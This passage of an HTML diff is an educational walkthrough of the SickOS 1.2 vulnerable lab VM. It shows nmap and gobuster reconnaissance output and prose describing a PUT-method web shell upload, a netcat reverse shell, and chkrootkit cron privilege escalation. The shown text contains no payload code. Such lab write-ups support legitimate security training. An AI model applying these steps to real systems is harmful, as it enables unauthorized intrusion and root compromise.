@@ -1,0 +1,954 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SICKOS 1.2 — Full Penetration Testing Walkthrough</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&family=JetBrains+Mono:wght@300;400;500;600;700&family=Orbitron:wght@400;500;600;700;800;900&display=swap');
+:root{--bg-primary:#0a0508;--bg-secondary:#12080c;--bg-card:#1a0e14;--bg-glass:rgba(26,14,20,0.75);--accent-red:#ff1a3a;--accent-orange:#ff6a1a;--border-color:rgba(255,26,58,0.15);--terminal-bg:#0d0608;--radius:12px;--radius-sm:8px;--text-primary:#f0e6ea;--text-secondary:#a8808a;--text-muted:#6a4550;--red-grad:linear-gradient(135deg,#ff1a3a 0%,#cc0020 50%,#8a0015 100%)}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{font-family:'Inter',sans-serif;background:var(--bg-primary);color:var(--text-primary);line-height:1.7;overflow-x:hidden}
+::-webkit-scrollbar{width:6px}
+::-webkit-scrollbar-track{background:var(--bg-primary)}
+::-webkit-scrollbar-thumb{background:var(--accent-red);border-radius:3px}
+::selection{background:var(--accent-red);color:#fff}
+h1,h2,h3,h4{font-family:'Orbitron',sans-serif;font-weight:700;letter-spacing:0.02em}
+pre,code,.terminal,.cmd-text{font-family:'JetBrains Mono',monospace}
+.hero{position:relative;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:2rem;overflow:hidden;background:linear-gradient(135deg,#0a0508 0%,#12080c 40%,#1a0a10 70%,#0a0508 100%)}
+#hero-canvas{position:absolute;top:0;left:0;width:100%;height:100%;z-index:0;opacity:0.5}
+.hero-content{position:relative;z-index:1;max-width:920px}
+.hero-badge{display:inline-block;font-family:'JetBrains Mono',monospace;font-size:0.7rem;letter-spacing:0.3em;color:var(--accent-red);background:rgba(255,26,58,0.08);border:1px solid rgba(255,26,58,0.25);padding:0.5rem 1.5rem;border-radius:100px;margin-bottom:1.5rem;text-transform:uppercase;font-weight:500}
+.hero h1{font-size:clamp(2.5rem,6vw,5rem);font-weight:900;line-height:1.1;margin-bottom:1.2rem;background:var(--red-grad);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.hero h1 .highlight{background:linear-gradient(135deg,#ff6a1a,#ff1a3a);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.hero p{font-size:clamp(0.95rem,1.6vw,1.15rem);color:var(--text-secondary);max-width:800px;margin:0 auto 2.5rem;line-height:1.8}
+.hero-actions{display:flex;gap:1rem;justify-content:center;flex-wrap:wrap}
+.btn{font-family:'Orbitron',sans-serif;font-weight:600;font-size:0.8rem;letter-spacing:0.08em;padding:1rem 2.5rem;border-radius:var(--radius-sm);border:none;cursor:pointer;transition:all 0.3s ease;text-transform:uppercase}
+.btn-primary{background:var(--red-grad);color:#fff;box-shadow:0 0 30px rgba(255,26,58,0.25)}
+.btn-primary:hover{transform:translateY(-2px);box-shadow:0 0 50px rgba(255,26,58,0.4)}
+.btn-secondary{background:transparent;color:var(--accent-red);border:1px solid rgba(255,26,58,0.3)}
+.btn-secondary:hover{background:rgba(255,26,58,0.08);border-color:var(--accent-red);transform:translateY(-2px)}
+.hero-logs{position:relative;z-index:1;margin-top:3rem;max-width:550px;width:100%;text-align:left}
+.log-line{font-family:'JetBrains Mono',monospace;font-size:0.78rem;color:var(--text-muted);opacity:0;animation:logFadeIn 0.5s ease forwards;padding:0.2rem 0;display:flex;align-items:center;gap:0.75rem}
+.log-line .log-dot{width:6px;height:6px;border-radius:50%;flex-shrink:0;display:inline-block}
+.log-dot.green{background:#00ff88;box-shadow:0 0 8px #00ff88}.log-dot.red{background:var(--accent-red);box-shadow:0 0 8px var(--accent-red)}.log-dot.orange{background:var(--accent-orange);box-shadow:0 0 8px var(--accent-orange)}
+@keyframes logFadeIn{to{opacity:1;transform:translateY(0)}}
+.floating-nav{position:fixed;top:0;left:0;right:0;z-index:1000;background:rgba(10,5,8,0.92);backdrop-filter:blur(20px);border-bottom:1px solid var(--border-color);padding:0 2rem;height:56px;display:flex;align-items:center;justify-content:space-between;transform:translateY(-100%);transition:transform 0.4s ease}
+.floating-nav.visible{transform:translateY(0)}.floating-nav .nav-brand{font-family:'Orbitron',sans-serif;font-size:0.8rem;font-weight:700;color:var(--accent-red);letter-spacing:0.12em}
+.floating-nav .nav-progress{flex:1;max-width:400px;margin:0 2rem;height:3px;background:rgba(255,255,255,0.04);border-radius:2px;overflow:hidden}
+.floating-nav .nav-progress-bar{height:100%;width:0%;background:var(--red-grad);border-radius:2px;transition:width 0.3s ease}
+.section{max-width:1200px;margin:0 auto;padding:5rem 2rem}.section-alt{background:rgba(255,26,58,0.015);border-top:1px solid var(--border-color);border-bottom:1px solid var(--border-color)}.section-inner{max-width:1100px;margin:0 auto}.section-inner-full{max-width:1200px;margin:0 auto}
+.section-header{text-align:center;margin-bottom:4rem}
+.section-number{font-family:'JetBrains Mono',monospace;font-size:0.7rem;font-weight:600;letter-spacing:0.2em;color:var(--accent-red);background:rgba(255,26,58,0.06);border:1px solid rgba(255,26,58,0.15);display:inline-block;padding:0.35rem 1.2rem;border-radius:100px;margin-bottom:1rem;text-transform:uppercase}
+.section-header h2{font-size:clamp(1.6rem,2.8vw,2.6rem);font-weight:800;margin-bottom:1rem;background:linear-gradient(135deg,#f0e6ea 0%,var(--accent-red) 100%);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.section-header p{color:var(--text-secondary);font-size:1rem;max-width:700px;margin:0 auto}
+.card{background:var(--bg-glass);backdrop-filter:blur(10px);border:1px solid var(--border-color);border-radius:var(--radius);padding:1.5rem;transition:all 0.3s ease}
+.card:hover{border-color:rgba(255,26,58,0.35);box-shadow:0 0 30px rgba(255,26,58,0.06);transform:translateY(-2px)}
+.card-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:1.5rem}
+.card-icon{width:48px;height:48px;border-radius:var(--radius-sm);background:rgba(255,26,58,0.1);border:1px solid rgba(255,26,58,0.2);display:flex;align-items:center;justify-content:center;font-size:1.2rem;margin-bottom:1rem;color:var(--accent-red);font-family:'Orbitron',sans-serif;font-weight:700}
+.card h3{font-family:'Inter',sans-serif;font-size:1.05rem;font-weight:600;margin-bottom:0.5rem;color:var(--text-primary)}
+.card p{color:var(--text-secondary);font-size:0.88rem;line-height:1.6}
+.terminal{background:var(--terminal-bg);border:1px solid rgba(255,26,58,0.12);border-radius:var(--radius);overflow:hidden;margin:1.5rem 0}
+.terminal-header{background:rgba(0,0,0,0.4);padding:0.6rem 1rem;display:flex;align-items:center;gap:0.5rem;border-bottom:1px solid rgba(255,255,255,0.04)}
+.terminal-dot{width:10px;height:10px;border-radius:50%}.terminal-dot.red{background:#ff5f56}.terminal-dot.yellow{background:#ffbd2e}.terminal-dot.green{background:#27c93f}
+.terminal-title{font-size:0.75rem;color:var(--text-muted);margin-left:0.5rem;font-family:'JetBrains Mono',monospace}
+.terminal-body{padding:1.25rem 1.5rem;font-family:'JetBrains Mono',monospace;font-size:0.82rem;line-height:1.7;color:var(--text-secondary);white-space:pre-wrap;word-break:break-word}
+.terminal-body .prompt{color:var(--accent-orange)}.terminal-body .cmd{color:var(--text-primary)}
+.terminal-body .output{color:var(--text-secondary)}.terminal-body .highlight{color:var(--accent-red)}
+.terminal-body .success{color:#00ff88}.terminal-body .warn{color:var(--accent-orange)}
+.flag-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:0.75rem;margin:1.5rem 0}
+.flag-item{background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius-sm);padding:0.85rem 1rem;text-align:center;transition:all 0.3s ease}
+.flag-item:hover{border-color:var(--accent-red);box-shadow:0 0 20px rgba(255,26,58,0.08)}
+.flag-item .flag-flag{font-family:'JetBrains Mono',monospace;font-size:0.85rem;font-weight:600;color:var(--accent-red);margin-bottom:0.2rem}
+.flag-item .flag-desc{font-size:0.78rem;color:var(--text-muted)}
+.flow-node{width:100%;max-width:520px;background:var(--bg-glass);backdrop-filter:blur(10px);border:1px solid var(--border-color);border-radius:var(--radius);padding:1.1rem 1.5rem;cursor:pointer;transition:all 0.3s ease;text-align:center;margin:0.25rem 0}
+.flow-node:hover,.flow-node.active{border-color:var(--accent-red);box-shadow:0 0 30px rgba(255,26,58,0.12);transform:scale(1.02)}
+.flow-node .fn-title{font-family:'Orbitron',sans-serif;font-size:0.82rem;font-weight:600;color:var(--accent-red);letter-spacing:0.06em}
+.flow-node .fn-detail{display:none;margin-top:0.75rem;font-size:0.85rem;color:var(--text-secondary);text-align:left;line-height:1.6}
+.flow-node.active .fn-detail{display:block}
+.flow-arrow{color:var(--text-muted);font-size:1.1rem;padding:0.2rem 0;text-align:center;font-family:'JetBrains Mono',monospace}
+.attack-flow{display:flex;flex-direction:column;align-items:center;padding:2rem 0}
+.services-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:0.75rem}
+.service-card{background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius-sm);padding:1rem;text-align:center;border-left:3px solid var(--accent-orange)}
+.service-card .sc-port{font-family:'JetBrains Mono',monospace;font-size:1rem;font-weight:600;color:var(--accent-orange)}
+.service-card .sc-service{font-size:0.82rem;color:var(--text-secondary);margin-top:0.2rem}
+.service-card .sc-desc{font-size:0.72rem;color:var(--text-muted);margin-top:0.2rem}
+.service-card.important{border-left-color:var(--accent-red);background:rgba(255,26,58,0.04)}
+.service-card.important .sc-port{color:var(--accent-red)}
+.vuln-stat{background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius-sm);padding:1.25rem;text-align:center}
+.vuln-stat .vs-label{font-size:0.7rem;color:var(--text-muted);text-transform:uppercase;letter-spacing:0.08em;font-weight:500;margin-bottom:0.3rem}
+.vuln-stat .vs-value{font-family:'JetBrains Mono',monospace;font-size:1rem;font-weight:600;color:var(--text-primary)}
+.vuln-stat .vs-value.danger{color:var(--accent-red)}.vuln-stat .vs-value.good{color:#00ff88}.vuln-stat .vs-value.info{color:var(--accent-orange)}
+.defense-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(280px,1fr));gap:1rem}
+.defense-card{background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius-sm);padding:1.25rem;border-left:3px solid #00ff88}
+.defense-card .dc-title{font-family:'Orbitron',sans-serif;font-size:0.78rem;font-weight:600;color:var(--text-primary);margin-bottom:0.5rem;letter-spacing:0.04em}
+.defense-card .dc-why{font-size:0.82rem;color:var(--accent-red);margin-bottom:0.3rem}.defense-card .dc-fix{font-size:0.82rem;color:#00ff88}
+.lab-panel{background:var(--bg-glass);backdrop-filter:blur(10px);border:1px solid var(--border-color);border-radius:var(--radius);padding:1.5rem;margin:1rem 0}
+.lab-panel h4{font-family:'Inter',sans-serif;font-size:1rem;font-weight:600;color:var(--accent-red);margin-bottom:0.75rem}
+.lab-panel p{font-size:0.85rem;color:var(--text-secondary);margin-bottom:0.75rem}
+.lab-input{width:100%;background:var(--terminal-bg);border:1px solid var(--border-color);border-radius:var(--radius-sm);padding:0.75rem 1rem;color:var(--text-primary);font-family:'JetBrains Mono',monospace;font-size:0.85rem;outline:none;transition:border-color 0.3s ease}
+.lab-input:focus{border-color:var(--accent-red)}
+.lab-btn{margin-top:0.75rem;font-family:'Orbitron',sans-serif;font-size:0.72rem;font-weight:600;letter-spacing:0.06em;padding:0.6rem 1.5rem;border-radius:var(--radius-sm);border:none;cursor:pointer;background:var(--red-grad);color:#fff;text-transform:uppercase;transition:all 0.3s ease}
+.lab-btn:hover{box-shadow:0 0 20px rgba(255,26,58,0.25);transform:translateY(-1px)}
+.lab-result{margin-top:0.75rem;padding:0.75rem 1rem;background:var(--terminal-bg);border:1px solid var(--border-color);border-radius:var(--radius-sm);font-family:'JetBrains Mono',monospace;font-size:0.78rem;color:var(--text-secondary);min-height:40px;white-space:pre-wrap}
+.labs-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(320px,1fr));gap:1.5rem}
+.concept-box{background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius-sm);padding:1rem;margin:0.75rem 0}
+.concept-box .cb-title{font-family:'Orbitron',sans-serif;font-size:0.72rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.3rem;text-transform:uppercase}
+.concept-box .cb-body{font-size:0.85rem;color:var(--text-secondary);line-height:1.6}
+.info-card{background:var(--bg-glass);backdrop-filter:blur(10px);border:1px solid var(--border-color);border-left:3px solid var(--accent-red);border-radius:var(--radius);padding:1.5rem;margin:1.5rem 0}
+.info-card h3{font-family:'Inter',sans-serif;font-size:1.05rem;font-weight:600;color:var(--text-primary);margin-bottom:0.5rem}
+.info-card p{font-size:0.88rem;color:var(--text-secondary);line-height:1.7}
+.diagram{display:flex;align-items:center;justify-content:center;gap:1rem;padding:1.5rem;flex-wrap:wrap}
+.diagram-node{padding:0.8rem 1.2rem;background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius-sm);text-align:center;font-size:0.82rem;color:var(--text-secondary);font-family:'JetBrains Mono',monospace}
+.diagram-node.diagram-highlight{border-color:var(--accent-red);color:var(--accent-red);background:rgba(255,26,58,0.06)}
+.diagram-arrow{color:var(--accent-orange);font-size:1.2rem}
+.scroll-indicator{position:absolute;bottom:2rem;left:50%;transform:translateX(-50%);z-index:1;animation:bounce 2s ease infinite;color:var(--text-muted);font-size:1.5rem;cursor:pointer}
+@keyframes bounce{0%,100%{transform:translateX(-50%) translateY(0)}50%{transform:translateX(-50%) translateY(8px)}}
+.inline-code{font-family:'JetBrains Mono',monospace;font-size:0.82rem;background:rgba(255,26,58,0.08);border:1px solid rgba(255,26,58,0.12);padding:0.15rem 0.5rem;border-radius:4px;color:var(--accent-red)}
+.reveal{opacity:0;transform:translateY(30px);transition:all 0.6s ease}.reveal.visible{opacity:1;transform:translateY(0)}
+@media(max-width:768px){.section{padding:3rem 1.25rem}.hero h1{font-size:2rem}.hero-actions{flex-direction:column}.labs-grid{grid-template-columns:1fr}.diagram{flex-direction:column}}
+.skill-tag{display:inline-block;font-family:'JetBrains Mono',monospace;font-size:0.7rem;padding:0.3rem 0.8rem;border-radius:100px;background:rgba(255,26,58,0.06);border:1px solid rgba(255,26,58,0.15);color:var(--text-secondary);margin:0.2rem;transition:all 0.2s ease}
+.skill-tag:hover{border-color:var(--accent-red);color:var(--accent-red)}
+.attack-chain{display:flex;flex-direction:column;align-items:center;padding:1.5rem 0}
+.chain-item{width:100%;max-width:500px;padding:0.9rem 1.2rem;background:var(--bg-glass);backdrop-filter:blur(10px);border:1px solid var(--border-color);border-radius:var(--radius-sm);text-align:center;margin:0.15rem 0;transition:all 0.3s ease;font-family:'Orbitron',sans-serif;font-size:0.78rem;letter-spacing:0.03em;color:var(--text-secondary)}
+.chain-item:hover{border-color:var(--accent-red);color:var(--accent-red);transform:translateX(4px)}
+.chain-item .ci-icon{display:inline-block;margin-right:0.5rem;font-family:'JetBrains Mono',monospace;color:var(--accent-orange)}
+.chain-arrow{color:var(--text-muted);font-size:1rem;font-family:'JetBrains Mono',monospace}
+.conclusion-chain{display:flex;flex-direction:column;align-items:center;gap:0.25rem;padding:2rem 0}
+.chain-node{padding:0.8rem 2rem;background:var(--bg-glass);backdrop-filter:blur(10px);border:1px solid var(--border-color);border-radius:var(--radius-sm);text-align:center;color:var(--text-secondary);transition:all 0.3s ease;font-family:'Orbitron',sans-serif;font-size:0.78rem;letter-spacing:0.04em;width:100%;max-width:450px}
+.chain-node:hover{border-color:var(--accent-red);color:var(--accent-red)}
+.hash-display{display:flex;align-items:center;gap:1rem;flex-wrap:wrap;padding:1rem;background:var(--terminal-bg);border:1px solid var(--border-color);border-radius:var(--radius-sm);font-family:'JetBrains Mono',monospace;font-size:0.72rem;margin:0.5rem 0}
+.hash-display .hd-label{color:var(--text-muted);font-weight:500}.hash-display .hd-value{color:var(--accent-red);word-break:break-all}
+.quote-block{max-width:800px;margin:3rem auto;padding:2rem;text-align:center;border-top:1px solid var(--border-color);border-bottom:1px solid var(--border-color)}
+.quote-block blockquote{font-size:1.1rem;color:var(--text-secondary);font-style:italic;line-height:1.8}
+.quote-block .quote-author{margin-top:1rem;font-family:'Orbitron',sans-serif;font-size:0.72rem;color:var(--accent-red);letter-spacing:0.1em;text-transform:uppercase}
+</style>
+</head>
+<body>
+<nav class="floating-nav" id="floatingNav">
+  <span class="nav-brand">SICKOS 1.2</span>
+  <div class="nav-progress"><div class="nav-progress-bar" id="navProgress"></div></div>
+  <span style="font-size:0.7rem;color:var(--text-muted);font-family:'JetBrains Mono',monospace;">Vulnerable VM</span>
+</nav>
+<section class="hero" id="hero">
+  <canvas id="hero-canvas"></canvas>
+  <div class="hero-content">
+    <div class="hero-badge">Offensive Security Walkthrough</div>
+    <h1>SICKOS <span class="highlight">1.2</span></h1>
+    <p>Understanding real-world penetration testing through web discovery, PUT method exploitation, reverse shell acquisition, shell stabilization, local enumeration, and cron-based privilege escalation.</p>
+    <div class="hero-actions">
+      <button class="btn btn-primary" onclick="document.getElementById('overview').scrollIntoView({behavior:'smooth'})">Start Walkthrough</button>
+      <button class="btn btn-secondary" onclick="document.getElementById('labs').scrollIntoView({behavior:'smooth'})">Launch Simulations</button>
+    </div>
+  </div>
+  <div class="hero-logs" id="heroLogs"></div>
+  <div class="scroll-indicator" onclick="document.getElementById('overview').scrollIntoView({behavior:'smooth'})">V</div>
+</section>
+
+<section class="section" id="overview">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 01</div>
+      <h2>Machine Overview</h2>
+      <p>SICKOS 1.2 is a deliberately vulnerable virtual machine that teaches web application misconfiguration exploitation, PUT method file upload, reverse shell acquisition, and cron-based privilege escalation via chkrootkit.</p>
+    </div>
+    <div class="info-card">
+      <h3>What is SICKOS 1.2?</h3>
+      <p>A vulnerable Linux VM designed for educational penetration testing. The lab demonstrates how a misconfigured web server with PUT method enabled on a hidden /test/ directory allows unauthenticated file upload. A web shell provides Remote Code Execution, which is upgraded to a reverse shell. Local enumeration reveals an outdated chkrootkit 0.49 installation that executes scripts from /tmp as root via cron, enabling privilege escalation to root.</p>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">W</div><h3>WebDAV Misconfig</h3><p>PUT method enabled on /test/ directory allows unauthenticated file upload. WebDAV features expose upload capabilities that should be restricted in production.</p></div>
+      <div class="card reveal"><div class="card-icon">S</div><h3>Web Shell</h3><p>PHP web shell (exec.php) enables remote command execution through HTTP GET parameters. The minimal payload allows flexible system interaction.</p></div>
+      <div class="card reveal"><div class="card-icon">R</div><h3>Reverse Shell</h3><p>Upgrading from web shell to reverse shell provides interactive access. Netcat listener captures the outbound connection from the target.</p></div>
+      <div class="card reveal"><div class="card-icon">P</div><h3>Shell Stabilization</h3><p>Python PTY spawn converts raw Netcat shell into fully interactive terminal with proper job control, tab completion, and terminal handling.</p></div>
+      <div class="card reveal"><div class="card-icon">C</div><h3>chkrootkit Exploit</h3><p>chkrootkit 0.49 executes /tmp/update as root via cron. Writing a malicious script to /tmp provides privilege escalation when the cron job triggers.</p></div>
+      <div class="card reveal"><div class="card-icon">R</div><h3>Root Access</h3><p>Complete system compromise. The cron-based escalation grants a root reverse shell, providing full access to all files including the flag.</p></div>
+    </div>
+    <div style="margin-top:2rem;text-align:center">
+      <h4 style="font-family:'Inter',sans-serif;font-size:0.95rem;font-weight:600;color:var(--text-primary);margin-bottom:0.75rem">Skills Learned</h4>
+      <div>
+        <span class="skill-tag">Network Discovery</span>
+        <span class="skill-tag">Port Scanning</span>
+        <span class="skill-tag">NSE Script Enumeration</span>
+        <span class="skill-tag">Gobuster Directory Brute-force</span>
+        <span class="skill-tag">HTTP Method Analysis</span>
+        <span class="skill-tag">PUT File Upload</span>
+        <span class="skill-tag">Web Shell Crafting</span>
+        <span class="skill-tag">Reverse Shell Techniques</span>
+        <span class="skill-tag">Netcat Listener</span>
+        <span class="skill-tag">Python PTY Stabilization</span>
+        <span class="skill-tag">System Enumeration</span>
+        <span class="skill-tag">chkrootkit Analysis</span>
+        <span class="skill-tag">Cron Job Exploitation</span>
+        <span class="skill-tag">Privilege Escalation</span>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="workflow">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 02</div>
+      <h2>Attack Flow Overview</h2>
+      <p>The complete attack chain follows a logical progression from zero knowledge to full system compromise through web misconfiguration discovery and cron-based privilege escalation.</p>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">Attacker Methodology</div>
+      <div class="cb-body">The attacker systematically enumerates the target to discover hidden resources, tests server capabilities, uploads a payload, establishes access, enumerates the system, and exploits a cron-based vulnerability for root. Each phase depends entirely on information from the previous step.</div>
+    </div>
+    <div class="attack-flow">
+      <div class="flow-node" data-detail="Ping sweep the 192.168.56.0/24 subnet to identify live hosts. A single target IP responds, providing the focus for all further scanning.">
+        <div class="fn-title">Network Discovery</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="Nmap scan reveals SSH on port 22 and HTTP (lighttpd 1.4.28) on port 80. The web server is the primary attack surface.">
+        <div class="fn-title">Service Enumeration</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="Nmap http-enum and Gobuster discover the /test/ directory. Hidden testing paths often have weaker security than production endpoints.">
+        <div class="fn-title">Web Directory Discovery</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="OPTIONS request reveals PUT and PROPFIND methods are enabled on /test/. This indicates WebDAV functionality that allows file upload.">
+        <div class="fn-title">HTTP Method Analysis</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="A PHP web shell is uploaded via PUT request. The shell executes commands passed through the cmd GET parameter.">
+        <div class="fn-title">Web Shell Upload</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="Reverse shell via bash TCP connection provides interactive access. Netcat listener on port 443 captures the outbound shell.">
+        <div class="fn-title">Reverse Shell</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="Python PTY spawn stabilizes the raw shell into a fully interactive terminal with job control and proper input handling.">
+        <div class="fn-title">Shell Stabilization</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="System enumeration reveals Ubuntu 12.04 and chkrootkit 0.49. chkrootkit executes /tmp/update as root via cron without validation.">
+        <div class="fn-title">Privilege Escalation</div>
+      </div>
+      <div class="flow-arrow">V</div>
+      <div class="flow-node" data-detail="Malicious reverse shell script placed in /tmp/update. Cron executes it as root, providing a root shell and complete system compromise.">
+        <div class="fn-title">Root Access & Flag</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="discovery">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 03</div>
+      <h2>Network Discovery</h2>
+      <p>The first step in every penetration test is identifying live hosts on the target network. Without a target, there is no attack.</p>
+    </div>
+    <div class="info-card">
+      <h3>Why Discovery Comes First</h3>
+      <p>Attackers begin with zero knowledge of the target environment. A ping sweep using Nmap's -sn flag sends ICMP echo requests to every IP in the subnet. Responding hosts become candidates for further investigation. This maps the network and identifies the target system.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">discovery.ps1</span></div>
+      <div class="terminal-body">
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">nmap -sn 192.168.56.0/24</span>
+<span class="output">Starting Nmap 7.92 ( https://nmap.org )</span>
+<span class="output">Nmap scan report for 192.168.56.105</span>
+<span class="success">Host is up (0.00038s latency).</span>
+<span class="output">MAC Address: 08:00:27:12:34:56 (Oracle VirtualBox)</span>
+<span class="output">Nmap done: 256 IP addresses (1 host up) scanned in 3.45s</span>
+      </div>
+    </div>
+    <div class="flag-grid">
+      <div class="flag-item"><span class="flag-flag">-sn</span><span class="flag-desc">Ping sweep discovery</span></div>
+      <div class="flag-item"><span class="flag-flag">192.168.56.0/24</span><span class="flag-desc">Target subnet</span></div>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">1</div><h3>Subnet Scanning</h3><p>Scanning the 192.168.56.0/24 subnet reveals all active hosts. In a lab environment, the target VM is identified among VirtualBox host-only network devices.</p></div>
+      <div class="card reveal"><div class="card-icon">2</div><h3>Target Located</h3><p>A single host at 192.168.56.105 responds to the ping sweep. This IP becomes the target for all subsequent enumeration and exploitation phases.</p></div>
+      <div class="card reveal"><div class="card-icon">3</div><h3>MAC Confirmation</h3><p>The Oracle VirtualBox MAC address confirms the target is a lab VM. This validates we are targeting the correct machine in the training environment.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="port-scan">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 04</div>
+      <h2>Port Scanning &amp; Service Enumeration</h2>
+      <p>Port scanning identifies which services are running on the target. Each open port represents a potential entry point into the system.</p>
+    </div>
+    <div class="info-card">
+      <h3>Understanding the Scan</h3>
+      <p>Nmap's -sC flag runs default NSE scripts for service fingerprinting, while -sV performs version detection. Together they reveal exactly what software is running and its version number. This information is critical for identifying known vulnerabilities.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">port-scan.ps1</span></div>
+      <div class="terminal-body">
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">nmap -sC -sV 192.168.56.105</span>
+<span class="output">Starting Nmap 7.92 ( https://nmap.org )</span>
+<span class="output">Nmap scan report for 192.168.56.105</span>
+<span class="highlight">PORT    STATE  SERVICE  VERSION</span>
+<span class="success">22/tcp  open   ssh      OpenSSH 6.0p1</span>
+<span class="success">80/tcp  open   http     lighttpd 1.4.28</span>
+<span class="output">Service Info: OS: Linux</span>
+      </div>
+    </div>
+    <div class="flag-grid">
+      <div class="flag-item"><span class="flag-flag">-sC</span><span class="flag-desc">Default NSE scripts</span></div>
+      <div class="flag-item"><span class="flag-flag">-sV</span><span class="flag-desc">Service version detection</span></div>
+    </div>
+    <div class="services-grid">
+      <div class="service-card"><span class="sc-port">22/tcp</span><span class="sc-service">SSH (OpenSSH 6.0p1)</span><span class="sc-desc">Remote shell</span></div>
+      <div class="service-card important"><span class="sc-port">80/tcp</span><span class="sc-service">HTTP (lighttpd 1.4.28)</span><span class="sc-desc">Primary attack surface</span></div>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">Attack Surface Analysis</div>
+      <div class="cb-body">No unusual services are exposed. Only SSH and HTTP are running. The attack surface is limited to the web service on port 80. Focus shifts entirely to web application enumeration and analysis.</div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="web-enum">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 05</div>
+      <h2>Web Enumeration</h2>
+      <p>After identifying the web server, the attacker enumerates hidden directories and resources. The question is: what exists on this server that is not directly visible?</p>
+    </div>
+    <div class="info-card">
+      <h3>Why Web Enumeration is Critical</h3>
+      <p>Web servers often contain hidden directories, admin panels, test endpoints, and backup files that are not linked from the main page. These hidden resources frequently have weaker security controls than production paths. Two tools are used: Nmap's http-enum script for quick checks, and Gobuster for deeper brute-force enumeration.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">web-enum.ps1</span></div>
+      <div class="terminal-body">
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">nmap --script http-enum 192.168.56.105</span>
+<span class="output">PORT   STATE SERVICE</span>
+<span class="output">80/tcp open  http</span>
+<span class="highlight">| http-enum:</span>
+<span class="success">|   /test/: Test directory</span>
+
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">gobuster dir -u http://192.168.56.105 -w /usr/share/wordlists/dirb/common.txt</span>
+<span class="output">====================================================</span>
+<span class="highlight">/test (Status: 200)</span>
+<span class="output">====================================================</span>
+      </div>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">Critical Finding: /test/</div>
+      <div class="cb-body">The /test/ directory is discovered. This is a development/testing path that is not part of the main application. Testing directories often have weaker security, debug features enabled, and misconfigured access controls. This is the entry point for the entire attack.</div>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">N</div><h3>Nmap http-enum</h3><p>Uses a built-in list of common web paths. Sends HTTP requests and checks response codes. 200 = exists, 404 = not found. Quick first pass for directory discovery.</p></div>
+      <div class="card reveal"><div class="card-icon">G</div><h3>Gobuster</h3><p>Directory brute-force tool that uses larger wordlists for deeper coverage. More thorough than Nmap's script but requires a wordlist file as input.</p></div>
+      <div class="card reveal"><div class="card-icon">T</div><h3>/test/ Significance</h3><p>Development directories often contain experimental code, debug utilities, and misconfigured services. The attacker immediately investigates this path for exploitable weaknesses.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="http-methods">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 06</div>
+      <h2>HTTP Method Analysis</h2>
+      <p>After discovering the /test/ directory, the attacker checks what HTTP methods the server allows. Certain methods like PUT can enable file upload if misconfigured.</p>
+    </div>
+    <div class="info-card">
+      <h3>Understanding HTTP Methods</h3>
